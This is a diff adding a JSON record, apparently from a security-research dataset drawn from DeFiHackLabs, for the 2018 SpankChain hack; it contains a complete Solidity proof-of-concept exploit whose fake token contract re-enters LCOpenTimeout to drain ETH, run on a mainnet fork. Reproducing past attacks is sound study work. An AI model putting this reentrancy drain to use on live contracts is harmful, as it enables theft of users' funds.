@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20181001_spankchain",
+  "slug": "spankchain_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "SpankChain",
+  "attack_date": "2018-10-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:etherscan.io/address/0xf91546835f756DA0c10cFa0CDA95b15577b84aA7#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : 155 $ETH\n// Attacker : https://etherscan.io/address/0xcf267eA3f1ebae3C29feA0A3253F94F3122C2199\n// Attack Contract : https://etherscan.io/address/0xc5918a927C4FB83FE99E30d6F66707F4b396900E\n// Vulnerable Contract : https://etherscan.io/address/0xf91546835f756DA0c10cFa0CDA95b15577b84aA7\n// Attack Tx : https://etherscan.io/tx/0x21e9d20b57f6ae60dac23466c8395d47f42dc24628e5a31f224567a2b4effa88\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0xf91546835f756DA0c10cFa0CDA95b15577b84aA7#code\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy :\n// Hacking God :\npragma solidity ^0.8.0;\n\ninterface ISpankChain {\n    function createChannel(\n        bytes32 _lcID,\n        address _partyI,\n        uint256 _confirmTime,\n        address _token,\n        uint256[2] memory _balances // [eth, token]\n    ) external payable;\n    function LCOpenTimeout(\n        bytes32 _lcID\n    ) external;\n\n    event DidLCOpen(\n        bytes32 indexed channelId,\n        address indexed partyA,\n        address indexed partyI,\n        uint256 ethBalanceA,\n        address token,\n        uint256 tokenBalanceA,\n        uint256 LCopenTimeout\n    );\n}\n\ncontract SpankChainExploit is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 6_467_248 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = address(0);\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        vm.deal(address(this), 5 ether); //simulation flashloan\n        SpankChainExploitHelper h = new SpankChainExploitHelper();\n        h.exploit{value: 5 ether}(32);\n        payable(address(0x0)).transfer(5 ether); //simulation replay flashloan\n    }\n\n    fallback() external payable {}\n}\n\ncontract SpankChainExploitHelper {\n    ISpankChain spankChain = ISpankChain(0xf91546835f756DA0c10cFa0CDA95b15577b84aA7);\n    uint256 limit;\n    uint256 count = 1;\n\n    function exploit(\n        uint256 c\n    ) public payable {\n        limit = c;\n        uint256[2] memory balances;\n        balances[0] = 5_000_000_000_000_000_000;\n        balances[1] = 1;\n        spankChain.createChannel{value: 5 ether}(\n            hex\"4e03657aea45a94fc7d47ba826c8d667c0d1e6e33a64a036ec44f58fa12d6c45\",\n            msg.sender,\n            type(uint256).max - block.timestamp + 1,\n            address(this),\n            balances\n        );\n        spankChain.LCOpenTimeout(hex\"4e03657aea45a94fc7d47ba826c8d667c0d1e6e33a64a036ec44f58fa12d6c45\");\n        payable(msg.sender).transfer(address(this).balance);\n    }\n\n    function transfer(address recipient, uint256 amount) public returns (bool) {\n        if (count < limit) {\n            count = count + 1;\n            spankChain.LCOpenTimeout(hex\"4e03657aea45a94fc7d47ba826c8d667c0d1e6e33a64a036ec44f58fa12d6c45\");\n        }\n        return true;\n    }\n\n    function transferFrom(address sender, address recipient, uint256 amount) public returns (bool) {\n        return true;\n    }\n\n    fallback() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2018-10/SpankChain_exp.sol",
+    "is_unlisted": true
+  }
+}
